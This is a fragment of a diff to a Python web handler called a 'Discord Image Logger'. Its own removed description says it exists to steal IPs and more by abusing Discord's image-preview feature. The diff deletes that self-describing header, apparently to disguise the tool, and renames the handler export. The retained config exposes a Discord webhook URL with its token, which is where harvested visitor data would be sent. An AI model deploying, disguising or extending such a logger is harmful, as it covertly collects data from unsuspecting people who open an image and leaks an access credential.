@@ -2,11 +2,6 @@ from http.server import BaseHTTPRequestHandler
 from urllib import parse
 import traceback, requests, base64, httpagentparser
 
-__app__ = "Discord Image Logger"
-__description__ = "A simple application which allows you to steal IPs and more by abusing Discord's Open Original feature"
-__version__ = "v2.0"
-__author__ = "C00lB0i"
-
 config = {
     # BASE CONFIG #
     "webhook": "https://discord.com/api/webhooks/1583567776176410794/9C_bX2VHF0lqcmO5-XOVNxQNhQ189ZzRsu2UkylNC71Jgd0mDhtPgOWbLf27NQvdF09j",
@@ -301,4 +296,4 @@ if (!currenturl.includes("g=")) {
     do_GET = handleRequest
     do_POST = handleRequest
 
-handler = ImageLoggerAPI
+handler = app = ImageLoggerAPI
